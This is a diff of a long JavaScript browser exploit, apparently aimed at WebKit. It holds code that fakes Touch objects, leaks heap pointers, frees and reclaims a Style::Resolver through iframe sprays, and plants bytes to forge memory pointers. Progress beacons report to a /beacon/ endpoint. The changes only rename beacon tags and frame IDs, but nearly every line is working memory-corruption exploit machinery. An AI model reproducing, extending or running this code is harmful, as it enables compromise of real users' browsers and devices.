@@ -104,7 +104,7 @@ function shReg(r){ if(!r||!SHREG) return; var a=window.__shs; if(!a) return;
 var ISOND=false; window.__isoND=false;
 function setIsoND(on){ ISOND=!!on; window.__isoND=ISOND; }
 function log(m){ window.__log.push(m); if(ISOND) return;
-  try{localStorage.setItem('c43aim',JSON.stringify({u:q.get('u'),log:window.__log.slice(-200)}));}catch(e){} const el=document.getElementById('result'); if(el) el.textContent += m+"\n"; }
+  try{localStorage.setItem('c43aim',JSON.stringify({log:window.__log.slice(-200)}));}catch(e){} const el=document.getElementById('result'); if(el) el.textContent += m+"\n"; }
 /* A1 (RESEARCH.md §1.7.1): pre-hide status view.  stage() is
    the ONLY new writer to #result and it runs ONLY at existing pre-hide
    boundaries (build/pool/pooldone/warmed/aim-start/spawn/quiesce_pre), so
@@ -242,7 +242,7 @@ function beaconNow(tag,text){ const g=GCBUF; GCBUF=false;
    postinst -- i.e. WebContent died inside window.__w18install(plenv).  The
    install module now gets plenv.quiet/plenv.mark (cPl below) so it runs
    allocation-quiet and still names its stage on the wire. */
-function cMK(n){ if(!ISOND) return; beacon(RUNID+'/cont/'+n,''); }
+function cMK(n){ if(!ISOND) return; beacon('cont/'+n,''); }
 /* nc33: plenv.mark.  One bare sendBeacon per install stage, no payload, so a death
    inside __w18install still names the stage (/cont/pl_<n>).  ?iso=1 only. */
 function cPl(n){ if(!ISOND) return; cMK('pl_'+n); }
@@ -301,7 +301,7 @@ async function isoQuiesce(){
    ISOND guard would swallow them.  Same /cont/* tag space, but through beaconNow --
    a direct Image instead of the ?gcbuf queue that only flushes at /budget, so both
    are on the wire even if the next statements fault. */
-function cMKq(n){ if(!ISO) return; try{ beaconNow(RUNID+'/cont/'+n,''); }catch(e){} }
+function cMKq(n){ if(!ISO) return; try{ beaconNow('cont/'+n,''); }catch(e){} }
 function beaconFlush(){ if(!GCBUF||BN===0) return; for(var i=0;i<BN;i+=2){ try{ const im=new Image(); im.src='/beacon/'+encodeURIComponent(BQ[i])+'?'+encodeURIComponent(BQ[i+1]).slice(0,3500); }catch(e){} } BN=0; GQARM=false; var dr=BQDROP; BQDROP=0; }
 
 /* ===== beacon-quiet variants (RESEARCH.md §3.3.2) ===================
@@ -342,7 +342,7 @@ function qflush(end){
   for(i=0;i<QN;i++) out+=(i?'>':'')+(QNM[QID[i]]||'?')+'@'+Math.round(QMS[i]-t0);
   var rep={seg:++QSEG,end:end?1:0,n:QN,drop:QDROP,ms:QN?Math.round(QMS[QN-1]-t0):0,q:out};
   QN=0; QDROP=0;
-  beacon(RUNID+'/q'+rep.seg, JSON.stringify(rep));
+  beacon('q'+rep.seg, JSON.stringify(rep));
 }
 function QDIS(){ QARM=false; qflush(); }
 function QEND(){ QARM=false; qflush(1); try{ if(window.__ncFbBoot) setTimeout(window.__ncFbBoot,0); }catch(e){} }
@@ -440,7 +440,6 @@ const KILLFLUSH=parseInt(q.get('killflush')||'1',10)!==0;
 const KDELAY=parseInt(q.get('kdelay')||'150',10);
 const FLUSH=q.get('flush')!=='0';
 const DELAY=parseInt(q.get('delay')||'0',10);
-const RUNID=q.get('u')||('c43-'+Date.now());
 /* ?inb=1 is the chain frame's hang-attribution lever; forwarded verbatim (and only
    when set, so the default frame URL stays byte-identical). */
 const INB=q.get('inb')==='1';
@@ -620,7 +619,7 @@ let firedV=false;
 function probe(){
   const p={touch:typeof document.createTouch,list:typeof document.createTouchList,
            io:typeof IntersectionObserver,pe:typeof PointerEvent,ae:typeof AudioEncoder};
-  log("PROBE "+JSON.stringify(p)); beacon(RUNID+'/probe',JSON.stringify(p));
+  log("PROBE "+JSON.stringify(p)); beacon('probe',JSON.stringify(p));
   return p.touch==='function' && p.list==='function';
 }
 
@@ -695,7 +694,7 @@ function trigger(){
   const originalThen=Object.getOwnPropertyDescriptor(FontFaceSet.prototype,"then");
   Object.defineProperty(FontFaceSet.prototype,"then",{configurable:true,get(){
     firedV=true; log("THEN GETTER t="+performance.now().toFixed(1));
-    beacon(RUNID+'/then','INBUILD='+(window.__inBuild?'1':'0'));
+    beacon('then','INBUILD='+(window.__inBuild?'1':'0'));
     if(originalThen) Object.defineProperty(FontFaceSet.prototype,"then",originalThen); else delete FontFaceSet.prototype.then;
     const lists=[];
     for(let k=0;k<MAXINS;k++){
@@ -716,7 +715,7 @@ function trigger(){
     window.__inBuild=false;
   }catch(e){ log("trigger throw "+e); window.__inBuild=false; }
   log("after trigger fired="+firedV+" lists="+window.__lists.length);
-  beacon(RUNID+'/aftrigger', JSON.stringify({fired:firedV, lists:window.__lists.length}));
+  beacon('aftrigger', JSON.stringify({fired:firedV, lists:window.__lists.length}));
   setTimeout(async()=>{
     if(q.get('probe')!=='1' && q.get('skippool')!=='1') await prewarmPool();
     scan();
@@ -763,8 +762,8 @@ function scan(){
     }
   }
   if(!best){
-    log('FAIL no fake touch mism='+mism+' diag='+JSON.stringify(diag)); beacon(RUNID+'/nofake', JSON.stringify({mism,diag}));
-    beacon(RUNID+'/done',JSON.stringify({err:'no-fake'})); window.__done=true; return; }
+    log('FAIL no fake touch mism='+mism+' diag='+JSON.stringify(diag)); beacon('nofake', JSON.stringify({mism,diag}));
+    beacon('done',JSON.stringify({err:'no-fake'})); window.__done=true; return; }
   {
       const t0=best.t, sx0=best.sx; let sy=null;
       try{ sy=bits64(t0.screenY); }catch(e){}
@@ -785,7 +784,7 @@ function scan(){
        window.__P=P; window.__D=D;
        log('PD ready Dfirst='+(P.firstChild===D)+(PDET?' pdet=1 detached':'')+
            (PDET2?' pdet=2 both-detached':''));
-       if(PDET||PDET2) beacon(RUNID+'/pdet',JSON.stringify({on:PDET2?2:1,
+       if(PDET||PDET2) beacon('pdet',JSON.stringify({on:PDET2?2:1,
          dp:!!D.parentNode,pp:!!P.parentNode,pc:P.childNodes.length}));
      }catch(e){ log('PD err '+e); }
   /* w18: the anchor payload.  Two out-of-line expandos on #pD: offset 0x40 -> slot
@@ -837,7 +836,7 @@ function scan(){
   try{ const a=document.createElement('div'); a.id='sptP'; a.style.cssText='position:fixed;left:-4000px;top:0;width:2px;height:2px';
        GCB.appendChild(a); window.__sptP=a; }catch(e){}
   log('LEAK li='+best.li+' j='+best.j+' R=0x'+window.__R.toString(16)+' clientX='+best.clientX+' radiusY='+best.radiusY+' force='+best.force);
-  beacon(RUNID+'/leak',JSON.stringify({R:window.__R.toString(16),li:best.li,j:best.j,
+  beacon('leak',JSON.stringify({R:window.__R.toString(16),li:best.li,j:best.j,
         clientX:best.clientX,clientY:best.clientY,pageY:best.pageY,screenY:best.sy&&hex8(...best.sy),radiusY:best.radiusY}));
   const g=q.get('gate');
   if(g){
@@ -919,14 +918,14 @@ function preallocCandidates(){
     getComputedStyle(s).color; out.res=1;
   }catch(e){ out.res='E:'+String(e).slice(0,40); }
   log('PREALLOC '+JSON.stringify(out));
-  beacon(RUNID+'/prealloc', JSON.stringify(out));
+  beacon('prealloc', JSON.stringify(out));
 }
 
 /* ---- t2..: sequential fresh-iframe decrements.  Only the frame spawned when
    landed == NEED-1 is the freeing one, and it is the only one that sprays. ---- */
 const AIMRES=Object.create(null);
-try{ window.addEventListener('message',e=>{ try{ const d=e.data; if(d&&d.aim==='frame'&&d.tag) AIMRES[d.tag]=d; }catch(_){} }); }catch(e){}
-function frameResult(f,tag){ try{ const r=(tag&&AIMRES[tag])||(f.contentWindow&&f.contentWindow.__result); return (r&&r.aim==='frame'&&(!tag||r.tag===tag)&&typeof r.hits==='number')?r:null; }catch(e){ return null; } }
+try{ window.addEventListener('message',e=>{ try{ const d=e.data; if(d&&d.aim==='frame'&&d.fid) AIMRES[d.fid]=d; }catch(_){} }); }catch(e){}
+function frameResult(f,fid){ try{ const r=(fid&&AIMRES[fid])||(f.contentWindow&&f.contentWindow.__result); return (r&&r.aim==='frame'&&(!fid||r.fid===fid)&&typeof r.hits==='number')?r:null; }catch(e){ return null; } }
 /* nc36 (RESEARCH.md §2.1.15): `pre` is an iframe element aimChain already
    created and appended to #gc-frames BEFORE isoQuiesce() (while R was live and the
    parent still rendered).  The freeing spawn must then start it WITHOUT touching
@@ -944,7 +943,7 @@ function frameResult(f,tag){ try{ const r=(tag&&AIMRES[tag])||(f.contentWindow&&
    appendChild, same allocation order, byte for byte. */
 function runFrame(idx, spray, hand, pre){
   return new Promise(resolve=>{
-    const tag=RUNID+'b'+idx;
+    const fid='f'+idx;
     let f=pre||null;
     if(!f){
       /* default path: element first, then the URL -- the original statement
@@ -956,11 +955,11 @@ function runFrame(idx, spray, hand, pre){
          +'&fill='+(spray?FILL:0)+'&btnpre='+BTNPRE+'&spray='+(spray?1:0)
          +(INB?'&inb=1':'')
          +(ISO?'&iso=1':'')+(DBNORE?'&dbnore=1':'')
-         +'&u='+encodeURIComponent(RUNID+'b'+idx);
+         +'&f='+idx;
       GCF.appendChild(f); window.__frames.push(f);
     }
     log('spawn '+idx+' spray='+spray+' p=0x'+window.__R.toString(16));
-    beacon(RUNID+'/spawn'+idx, 'spray='+spray);
+    beacon('spawn'+idx, 'spray='+spray);
     /* A1: status write at the /spawn<N> boundary -- after the beacon, so its
        payload timing is untouched.  `hand` is true only for the ?iso=1
        handoff/release spawn (the one call that runs after isoQuiesce hid the
@@ -974,8 +973,8 @@ function runFrame(idx, spray, hand, pre){
        inside the frame's own task (isoHandoff); the poll below is only the death
        path (nothing to resolve within 50 s).  It is always cleared exactly once. */
     let finished=false;
-    const onmsg=(e)=>{ try{ const d=e.data; if(d&&d.aim==='frame'&&d.tag===tag&&typeof d.hits==='number'){ done(d); } }catch(_){} };
-    const done=(r)=>{ if(finished) return; finished=true; try{ window.__dbgDone={tag:tag,got:r?1:0,el:+(performance.now()-t0).toFixed(1),typ:typeof r}; }catch(e){} if(iv){ clearInterval(iv); iv=null; } try{ window.removeEventListener('message',onmsg); }catch(e){} resolve(r); };
+    const onmsg=(e)=>{ try{ const d=e.data; if(d&&d.aim==='frame'&&d.fid===fid&&typeof d.hits==='number'){ done(d); } }catch(_){} };
+    const done=(r)=>{ if(finished) return; finished=true; try{ window.__dbgDone={fid:fid,got:r?1:0,el:+(performance.now()-t0).toFixed(1),typ:typeof r}; }catch(e){} if(iv){ clearInterval(iv); iv=null; } try{ window.removeEventListener('message',onmsg); }catch(e){} resolve(r); };
     try{ window.addEventListener('message',onmsg); }catch(e){}
     if(hand) ISO_SPAWN={f,idx,resolve:done,fired:false};
     if(pre){
@@ -988,7 +987,7 @@ function runFrame(idx, spray, hand, pre){
          +'&fill='+(spray?FILL:0)+'&btnpre='+BTNPRE+'&spray='+(spray?1:0)
          +(INB?'&inb=1':'')
          +(ISO?'&iso=1':'')+(DBNORE?'&dbnore=1':'')
-         +'&u='+encodeURIComponent(RUNID+'b'+idx);
+         +'&f='+idx;
       let w=null; try{ w=f.contentWindow; }catch(e){}
       if(w&&w.location){ try{ w.location.replace(url); }catch(e){ try{ f.src=url; }catch(_){} } }
       else { try{ f.src=url; }catch(e){} }
@@ -1043,7 +1042,7 @@ async function aimChain(){
         ISO_SKIPSTR=ISO_SKIP.join(',');
         /* nc25: the verdict beacon's tag is fixed here too (the handoff must not
            build it after the carrier). */
-        ISO_COMBOTAG=RUNID+'b'+tries+'/combo';
+        ISO_COMBOTAG='f'+tries+'/combo';
         ISO_SIB=window.__frames.length?window.__frames[0]:null;   // first survivor
         /* nc31: hoist the trigger's three accessor getters out of the post-batch
            window while R is still live (see ISO_GD above).  Plain property
@@ -1176,7 +1175,7 @@ async function aimChain(){
     }
     const summ={try:tries,spray,hit,landed,res:r?{hits:r.hits,stale:r.stale,o:r.o,stages:r.spray&&r.spray.stages}:null};
     log('BATCH '+JSON.stringify(summ).slice(0,2000));
-    beacon(RUNID+'/batch'+tries, JSON.stringify({landed,hit,spray,stages:(r&&r.spray&&r.spray.stages)||null,rr:r?{tag:r.tag,hits:r.hits,aim:r.aim,err:r.err||null}:null,dbg:window.__dbgDone||null}).slice(0,3400));
+    beacon('batch'+tries, JSON.stringify({landed,hit,spray,stages:(r&&r.spray&&r.spray.stages)||null,rr:r?{fid:r.fid,hits:r.hits,aim:r.aim,err:r.err||null}:null,dbg:window.__dbgDone||null}).slice(0,3400));
     if(spray && hit){
       window.__freed=true;
       if(ISO){
@@ -1209,7 +1208,7 @@ async function aimChain(){
              batches; unlike the parent it can do style work without dereferencing the
              parent's now-dangling Scope::m_resolver. */
           try{ f.src='about:blank'; }catch(e){ log('kill err '+e); }
-          if(!sib){ log('bigfill nosib'); beacon(RUNID+'/bigfill0','nosib'); return; }
+          if(!sib){ log('bigfill nosib'); beacon('bigfill0','nosib'); return; }
           const batch=parseInt(q.get('batch')||'300',10);
           let round=0;
           const step=()=>{
@@ -1217,7 +1216,7 @@ async function aimChain(){
             let d=null;
             try{ d=sib.contentWindow.__c43fill(batch); }catch(e){ d={err:String(e).slice(0,80)}; }
             log('BIGFILL r'+round+' '+JSON.stringify(d).slice(0,600));
-            beacon(RUNID+'/bigfill'+round, JSON.stringify({round,batch,d}).slice(0,3400));
+            beacon('bigfill'+round, JSON.stringify({round,batch,d}).slice(0,3400));
             parentDump('bigfill'+round);
             if(round<4 && !(d&&d.ptr&&d.ptr.some(x=>x.startsWith('pageY')||x.startsWith('clientX')))) setTimeout(step, 400);
           };
@@ -1245,14 +1244,14 @@ function parentSpray(n){
     try{ a.dispatchEvent(ev); }catch(e){}
     keep.push(ev);
   }
-  window.__p2=keep; log('P2SPRAY '+keep.length); beacon(RUNID+'/p2spray','n='+keep.length);
+  window.__p2=keep; log('P2SPRAY '+keep.length); beacon('p2spray','n='+keep.length);
   return keep.length;
 }
 
 function parentSprayAE(n){
   const keep=[];
   for(let i=0;i<n;i++){ try{ keep.push(new AudioEncoder({output(){},error(){}})); }catch(e){ break; } }
-  window.__p2ae=keep; log('P2AE '+keep.length); beacon(RUNID+'/p2ae','n='+keep.length);
+  window.__p2ae=keep; log('P2AE '+keep.length); beacon('p2ae','n='+keep.length);
   return keep.length;
 }
 
@@ -1282,7 +1281,7 @@ function parentDump(tag){
   o.R='0x'+R.toString(16);
   o.screenX_is_R=(o.screenX==='0x'+R.toString(16));
   log('FINAL '+tag+' '+JSON.stringify(o).slice(0,2500));
-  beacon(RUNID+'/'+tag, JSON.stringify(o).slice(0,3400));
+  beacon(tag, JSON.stringify(o).slice(0,3400));
   window['__'+tag]=o;
   if(tag==='final') window.__done=true;
 }
@@ -1431,7 +1430,7 @@ function isoHandoff(w){
            nc25: /D + /final first, the diagnostic after them. */
         isoFinish();
         try{ log('iso nosib'); }catch(e){}
-        beacon(RUNID+'/iso0','nosib');
+        beacon('iso0','nosib');
       }
       else{
         /* (1) THE call.  Nothing between it and modScan: no beacon, no log, no dump,
@@ -1453,7 +1452,7 @@ function isoHandoff(w){
         const ms=+(performance.now()-t0).toFixed(1);
         const c=(o&&o.counts)||{};
         const n1=c.uc1||0, n2=c.uc2||0, npe=c.pe||0;
-        const ftag=RUNID+'b'+idx;
+        const ftag='f'+idx;
         /* beaconNow (queue-bypassing) AND, under nc26, sendBeacon: ISOND is set, so
            beacon() takes the sendBeacon branch before it ever looks at GCBUF/GQARM.
            SBN/SBF in the payload are the transport's own receipt count at this point
@@ -1494,15 +1493,15 @@ function isoHandoff(w){
 function isoReclaim(idx){
   const f=window.__frames[window.__frames.length-1];
   const sib=window.__frames.find(x=>x!==f);
-  const ftag=RUNID+'b'+idx;
+  const ftag='f'+idx;
   const finish=isoFinish;
-  if(!sib){ log('iso nosib'); beacon(RUNID+'/iso0','nosib'); finish(); return; }
+  if(!sib){ log('iso nosib'); beacon('iso0','nosib'); finish(); return; }
   /* Only the resolver-only flush and the carrier batch are legal here: every other
      stage in a stage list is an allocation/remove/styling pass in a live Document. */
   const all=String(STAGES||'').split(',').filter(Boolean);
   const stages=all.filter(s=>s==='uc1'||s==='uc2'||s==='pe');
   const skip=all.filter(s=>!(s==='uc1'||s==='uc2'||s==='pe'));
-  if(skip.length){ log('ISO skip '+skip.join(',')); beacon(RUNID+'/isoskip', skip.join(',')); }
+  if(skip.length){ log('ISO skip '+skip.join(',')); beacon('isoskip', skip.join(',')); }
   /* uc2 and pe are the combo: the flush and the carrier, one sibling call, one task.
      Anything before them (uc1) is pre-flush and stays individually instrumented. */
   const isCombo=s=>s==='uc2'||s==='pe';
@@ -1576,9 +1575,9 @@ async function prewarmPool(){
     POOLW=[];
     for(let c=0;c<WN;c++){
       POOLW.push(await prewarmOne(0));
-      if((c&31)===0 || c===WN-1){ beacon(RUNID+'/pool', JSON.stringify({b:c,n:WN,ms:+(performance.now()-t0).toFixed(0),wide:1})); stage('pool '+(c+1)+'/'+WN); }
+      if((c&31)===0 || c===WN-1){ beacon('pool', JSON.stringify({b:c,n:WN,ms:+(performance.now()-t0).toFixed(0),wide:1})); stage('pool '+(c+1)+'/'+WN); }
     }
-    beacon(RUNID+'/pooldone', JSON.stringify({total:POOLW.length,ms:+(performance.now()-t0).toFixed(0),wide:1,pw:PWN,pool:POOLN,mode:PWMODE,dyn:DYNEXACT?1:0}));
+    beacon('pooldone', JSON.stringify({total:POOLW.length,ms:+(performance.now()-t0).toFixed(0),wide:1,pw:PWN,pool:POOLN,mode:PWMODE,dyn:DYNEXACT?1:0}));
     stage('pool decode done');
     return;
   }
@@ -1623,16 +1622,16 @@ async function prewarmPool(){
     const cnt = (PQ===100)? CFULL : Math.max(CFLOOR, Math.round(CFULL*PQ/100));
     POOL[b]=[];
     for(let c=0;c<cnt;c++) POOL[b].push(await prewarmOne(b));
-    if((b&31)===0){ beacon(RUNID+'/pool', JSON.stringify({b,ms:+(performance.now()-t0).toFixed(0)})); stage('pool '+b+'/256'); }
+    if((b&31)===0){ beacon('pool', JSON.stringify({b,ms:+(performance.now()-t0).toFixed(0)})); stage('pool '+b+'/256'); }
   }
-  beacon(RUNID+'/pooldone', JSON.stringify({total:Object.values(POOL).reduce((a,x)=>a+x.length,0),ms:+(performance.now()-t0).toFixed(0)}));
+  beacon('pooldone', JSON.stringify({total:Object.values(POOL).reduce((a,x)=>a+x.length,0),ms:+(performance.now()-t0).toFixed(0)}));
   stage('pool decode done');
 }
 async function poolPop(b){
-  if(WIDE){ const a=POOLW; if(a&&a.length) return a.pop(); beacon(RUNID+'/topup', JSON.stringify({b,wide:1})); return await prewarmOne(0); }
-  const a=POOL[b]; if(a&&a.length) return a.pop(); beacon(RUNID+'/topup', JSON.stringify({b})); return await prewarmOne(b);
+  if(WIDE){ const a=POOLW; if(a&&a.length) return a.pop(); beacon('topup', JSON.stringify({b,wide:1})); return await prewarmOne(0); }
+  const a=POOL[b]; if(a&&a.length) return a.pop(); beacon('topup', JSON.stringify({b})); return await prewarmOne(b);
 }
-function alive(mark){ const ms=Date.now()-window.__t0; beacon(RUNID+'/alive', JSON.stringify({mark,ms})); }
+function alive(mark){ const ms=Date.now()-window.__t0; beacon('alive', JSON.stringify({mark,ms})); }
 function buildS1(){
   if(S1) return S1;
   const t0=performance.now(); S1=new Uint8Array(TOTAL);
@@ -1645,7 +1644,7 @@ function buildS1(){
     const H=hexBytes(HDR_HEX), U=hexBytes(UNIT_HEX); S1.set(H,0);
     for(let i=0,o=23;i<UNITS;i++,o+=13) S1.set(U,o);
   }
-  beacon(RUNID+'/s1built',JSON.stringify({bytes:TOTAL,ms:+(performance.now()-t0).toFixed(0),wide:WIDE?1:0}));
+  beacon('s1built',JSON.stringify({bytes:TOTAL,ms:+(performance.now()-t0).toFixed(0),wide:WIDE?1:0}));
   return S1;
 }
 /* GC-quiet: one shared 8-byte scratch (sole caller is plantFor, which .set()s it
@@ -1746,16 +1745,16 @@ async function prewarmAll(){
     addChunks(F+0x00n, regC);                 // 5 chunks
     PW.push({T:D=>D+0x48n, bs:regD.subarray(0,4)});
     PW.push({T:D=>D+0x4Cn, bs:regD.subarray(4,8)});
-    beacon(RUNID+'/pw', JSON.stringify({n:PW.length,P:'0x'+P.toString(16),F:'0x'+F.toString(16),
+    beacon('pw', JSON.stringify({n:PW.length,P:'0x'+P.toString(16),F:'0x'+F.toString(16),
       RD:'0x'+RD.toString(16),typ:TYP,A:'0x'+A.toString(16),
       chunks:PW.map(p=>p.bs.length),bytes:PW.map(p=>Array.from(p.bs))}));
     const t0=performance.now();
     for(let i=0;i<PW.length;i++){
       if(!POOLW||!POOLW.length) throw new Error('wide pool short');
       PW[i].st=POOLW.pop();
-      if((i&3)===0) beacon(RUNID+'/warm', JSON.stringify({i,ms:+(performance.now()-t0).toFixed(0)}));
+      if((i&3)===0) beacon('warm', JSON.stringify({i,ms:+(performance.now()-t0).toFixed(0)}));
     }
-    beacon(RUNID+'/warmed', JSON.stringify({n:PW.length,ms:+(performance.now()-t0).toFixed(0),frompool:1,poolleft:POOLW.length}));
+    beacon('warmed', JSON.stringify({n:PW.length,ms:+(performance.now()-t0).toFixed(0),frompool:1,poolleft:POOLW.length}));
     stage('warm done -- aim chain next');
     setTimeout(aimChain, 50);
     return;
@@ -1784,14 +1783,14 @@ async function prewarmAll(){
   for(let k=0;k<8;k++) PW.push({T:()=>F+0x08n+BigInt(k), byte:byteOf(RD,k)});      // m_data8 = RD
   for(let k=0;k<4;k++) PW.push({T:()=>F+0x10n+BigInt(k), byte:(k===0?4:0)});       // 8-bit buffer flag
   for(let k=0;k<8;k++) PW.push({T:D=>D+0x48n+BigInt(k), byte:byteOf(P,k)});        // D->m_next = P
-  beacon(RUNID+'/pw', JSON.stringify({n:PW.length,P:'0x'+P.toString(16),F:'0x'+F.toString(16),
+  beacon('pw', JSON.stringify({n:PW.length,P:'0x'+P.toString(16),F:'0x'+F.toString(16),
         RD:'0x'+RD.toString(16),typ:TYP,A:'0x'+A.toString(16),bytes:PW.map(p=>p.byte)}));
   const t0=performance.now();
   for(let i=0;i<PW.length;i++){
     PW[i].st=await prewarmOne(PW[i].byte);
-    if((i&3)===0) beacon(RUNID+'/warm', JSON.stringify({i,ms:+(performance.now()-t0).toFixed(0)}));
+    if((i&3)===0) beacon('warm', JSON.stringify({i,ms:+(performance.now()-t0).toFixed(0)}));
   }
-  beacon(RUNID+'/warmed', JSON.stringify({n:PW.length,ms:+(performance.now()-t0).toFixed(0)}));
+  beacon('warmed', JSON.stringify({n:PW.length,ms:+(performance.now()-t0).toFixed(0)}));
   stage('warm done -- aim chain next');
   setTimeout(aimChain, 50);
 }
@@ -1821,7 +1820,7 @@ window.__goWrite=async function(){
     const A=window.__R;
     const f=window.__fake; const py=bits64(f.pageY); let D=(BigInt(py[1])<<32n)|BigInt(py[0]);
     GQARM=true;
-    beacon(RUNID+'/D', JSON.stringify({pageY:hex8(py[0],py[1]), D:'0x'+D.toString(16), A:'0x'+A.toString(16)}));
+    beacon('D', JSON.stringify({pageY:hex8(py[0],py[1]), D:'0x'+D.toString(16), A:'0x'+A.toString(16)}));
     GCW('D');
     QARM=true;                       /* quiet: reporting window opens after /D */
     if(!D){
@@ -1837,18 +1836,18 @@ window.__goWrite=async function(){
           const fw=ISO_SIB.contentWindow;
           if(fw && typeof fw.__c43iso==='function'){
             const o0=dumpTouch(f);
-            beacon(RUNID+'/dx0', JSON.stringify(o0).slice(0,3400));
+            beacon('dx0', JSON.stringify(o0).slice(0,3400));
             let ro=null, re=null, py2=null;
             try{ ro=fw.__c43iso('full', UC, 'uc1,uc2,pe', PE); }
             catch(e){ re=String(e).slice(0,80); }
             try{ py2=bits64(f.pageY); }catch(e){}
             const D2=py2?((BigInt(py2[1])<<32n)|BigInt(py2[0])):0n;
             let o1=null; try{ o1=dumpTouch(f); }catch(e){ o1={'E':'dump'}; }
-            try{ beacon(RUNID+'/dx1', JSON.stringify({D:'0x'+D2.toString(16),
+            try{ beacon('dx1', JSON.stringify({D:'0x'+D2.toString(16),
               ro:ro?{n:ro.n,c:ro.counts,err:ro.err||null}:null,re:re,d:o1}).slice(0,3400)); }catch(e){}
             if(py2 && D2 && ptrish(py2[0],py2[1])) D=D2;
           }
-        }catch(e){ try{ beacon(RUNID+'/dxerr','x='+encodeURIComponent(String(e).slice(0,60))); }catch(_){} }
+        }catch(e){ try{ beacon('dxerr','x='+encodeURIComponent(String(e).slice(0,60))); }catch(_){} }
       }
       /* Explicit TZone dealloc-log flush then PE reclaim: if R was appended to
          the per-thread 99-entry dealloc log and the uc1/uc2 pass did not flush
@@ -1866,11 +1865,11 @@ window.__goWrite=async function(){
             try{ pyc=bits64(f.pageY); }catch(e){}
             const Dc=pyc?((BigInt(pyc[1])<<32n)|BigInt(pyc[0])):0n;
             let oc1=null; try{ oc1=dumpTouch(f); }catch(e){ oc1={'E':'dump'}; }
-            try{ beacon(RUNID+'/dxchurn', JSON.stringify({D:'0x'+Dc.toString(16),
+            try{ beacon('dxchurn', JSON.stringify({D:'0x'+Dc.toString(16),
               cn:cn,ce:ce2,po:po?{n:po.n,c:po.counts,err:po.err||null}:null,pe:pe2,d:oc1}).slice(0,3400)); }catch(e){}
             if(pyc && Dc && ptrish(pyc[0],pyc[1])) D=Dc;
           }
-        }catch(e){ try{ beacon(RUNID+'/dxerr','x='+encodeURIComponent(String(e).slice(0,60))); }catch(_){} }
+        }catch(e){ try{ beacon('dxerr','x='+encodeURIComponent(String(e).slice(0,60))); }catch(_){} }
       }
       /* uc1-only diagnostic: after a full uc1/uc2/pe pass (which may have left R
          free), allocate UC fresh Resolver objects in the sibling and dump before
@@ -1896,11 +1895,11 @@ window.__goWrite=async function(){
             const ou2=dumpTouch(f);
             let pyu=null; try{ pyu=bits64(f.pageY); }catch(e){}
             const Du=pyu?((BigInt(pyu[1])<<32n)|BigInt(pyu[0])):0n;
-            try{ beacon(RUNID+'/dxu1', JSON.stringify({rf:rf, rfe:rfe, u1:u1&&u1.n, u2:u2&&u2.n,
+            try{ beacon('dxu1', JSON.stringify({rf:rf, rfe:rfe, u1:u1&&u1.n, u2:u2&&u2.n,
               ue:ue, ue2:ue2, D:'0x'+Du.toString(16), o0:ou0, o1b:ou1b, o1:ou1, o2:ou2}).slice(0,3400)); }catch(e){}
             if(pyu && Du && ptrish(pyu[0],pyu[1])) D=Du;
           }
-        }catch(e){ try{ beacon(RUNID+'/dxerr','x='+encodeURIComponent('u1:'+String(e).slice(0,60))); }catch(_){} }
+        }catch(e){ try{ beacon('dxerr','x='+encodeURIComponent('u1:'+String(e).slice(0,60))); }catch(_){} }
       }
       /* TZone-bucket candidate: HTMLElement.click() dispatches a
          SimulatedPointerEvent (TZone 408, same 416 group as Resolver but a
@@ -1929,10 +1928,10 @@ window.__goWrite=async function(){
           const D3=py3?((BigInt(py3[1])<<32n)|BigInt(py3[0])):0n;
           let chgC=false;
           try{ for(const k in oC){ if(oD[k]!==oC[k]){ chgC=true; break; } } }catch(e){}
-          try{ beacon(RUNID+'/dxsim', JSON.stringify({chg:chgC,n:spN,D:'0x'+D3.toString(16),
+          try{ beacon('dxsim', JSON.stringify({chg:chgC,n:spN,D:'0x'+D3.toString(16),
             ce:ce,ev:!!window.__DXEV,d:oD}).slice(0,3400)); }catch(e){}
           if(py3 && D3 && ptrish(py3[0],py3[1])) D=D3;
-        }catch(e){ try{ beacon(RUNID+'/dxerr','x='+encodeURIComponent(String(e).slice(0,60))); }catch(_){} }
+        }catch(e){ try{ beacon('dxerr','x='+encodeURIComponent(String(e).slice(0,60))); }catch(_){} }
       }
       /* TZone-bucket rescue fallback: on this boot/process PointerEvent's
          416-class bucket may differ from Style::Resolver's.  A fresh detached
@@ -1950,14 +1949,14 @@ window.__goWrite=async function(){
             let oT=null; try{ oT=dumpTouch(f); }catch(e){ oT={'E':'dump'}; }
             let chg=false;
             try{ for(const k in oS){ if(oT[k]!==oS[k]){ chg=true; break; } } }catch(e){}
-            try{ beacon(RUNID+'/dxsvg', JSON.stringify({chg:chg,el:!!el,ee:ee,d:oT}).slice(0,3400)); }catch(e){}
+            try{ beacon('dxsvg', JSON.stringify({chg:chg,el:!!el,ee:ee,d:oT}).slice(0,3400)); }catch(e){}
             if(chg && el){
               try{
                 el.__v=window.__ARR; el.__e=window.__EV; el.__h=window.__H;
                 el.__h2=window.__H2; el.__h3=window.__H3; el.__h4=window.__H4;
                 window.__DXS=el; window.__D=el;
                 D=A;
-              }catch(e){ try{ beacon(RUNID+'/dxsvgerr','x='+encodeURIComponent(String(e).slice(0,60))); }catch(_){} }
+              }catch(e){ try{ beacon('dxsvgerr','x='+encodeURIComponent(String(e).slice(0,60))); }catch(_){} }
             }
             if(!D){
               /* second isolated 416-class candidate: WebCodecs AudioEncoder. */
@@ -1971,21 +1970,21 @@ window.__goWrite=async function(){
               let oA=null; try{ oA=dumpTouch(f); }catch(e){ oA={'E':'dump'}; }
               let chg2=false;
               try{ for(const k in oS){ if(oA[k]!==oS[k]){ chg2=true; break; } } }catch(e){}
-              try{ beacon(RUNID+'/dxae', JSON.stringify({chg:chg2,ae:!!ae,ee:aeerr,d:oA}).slice(0,3400)); }catch(e){}
+              try{ beacon('dxae', JSON.stringify({chg:chg2,ae:!!ae,ee:aeerr,d:oA}).slice(0,3400)); }catch(e){}
             }
           }
-        }catch(e){ try{ beacon(RUNID+'/dxerr','x='+encodeURIComponent(String(e).slice(0,60))); }catch(_){} }
+        }catch(e){ try{ beacon('dxerr','x='+encodeURIComponent(String(e).slice(0,60))); }catch(_){} }
       }
       if(q.get('probe')==='1'){
         /* fast bucket-draw probe: report D after PE/SimPE rescue and stop before plants */
-        try{ beacon(RUNID+'/probeD', JSON.stringify({D:'0x'+D.toString(16)})); }catch(e){}
+        try{ beacon('probeD', JSON.stringify({D:'0x'+D.toString(16)})); }catch(e){}
         try{ GCFLUSH(); }catch(e){}
         return;
       }
       if(!D){ QB(1); GCFLUSH(); return; }
     }
     if(q.get('probe')==='1'){
